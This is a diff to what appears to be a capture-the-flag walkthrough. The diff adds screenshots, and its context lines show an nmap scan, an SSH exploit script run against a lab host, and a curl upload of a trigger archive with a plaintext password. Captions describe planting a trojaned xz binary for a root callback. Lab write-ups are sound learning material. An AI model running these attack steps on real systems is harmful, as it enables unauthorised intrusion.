@@ -33,6 +33,8 @@ nmap -sV -sC -p 22,80 10.129.248.123
 
 Port `80/tcp` enforces HTTP Basic Authentication (`Zentara`), while `22/tcp` exposes OpenSSH 10.6 running inside an Alpine/musl environment.
 
+![Service discovery](./images/step-01.png)
+
 ---
 
 ## 2. SSH Validation (`SALTPHANTOM-SSH`)
@@ -42,6 +44,8 @@ Using `saltphantom_ssh.py` against the `alpine` account confirmed the `CVE-2026-
 ```bash
 python saltphantom_ssh.py 10.129.248.123 -p 22 -u alpine -i
 ```
+
+![SALTPHANTOM-SSH foothold](./images/step-02.png)
 
 ---
 
@@ -57,6 +61,12 @@ ssh bob@10.129.248.123
 ```
 
 User flag verified (`<REDACTED_USER_FLAG>`).
+
+![Firefox profile enumeration](./images/step-03.png)
+![Profile directory](./images/step-04.png)
+![Recovered logins.json](./images/step-05.png)
+![SSH access as bob](./images/step-06.png)
+![User flag verification](./images/step-07.png)
 
 ---
 
@@ -75,6 +85,13 @@ curl -u bob:CorrectHorseBatteryStaple -F 'archive=@trigger.tar.xz' -F 'workspace
 ```
 
 Root flag verified on host (`<REDACTED_ROOT_FLAG>`).
+
+![Static trojan xz compilation](./images/step-08.png)
+![Packaging plant.tar](./images/step-09.png)
+![Uploading plant.tar](./images/step-10.png)
+![Triggering decompression](./images/step-11.png)
+![Host root callback](./images/step-12.png)
+![Root flag verification](./images/step-13.png)
 
 ---
 
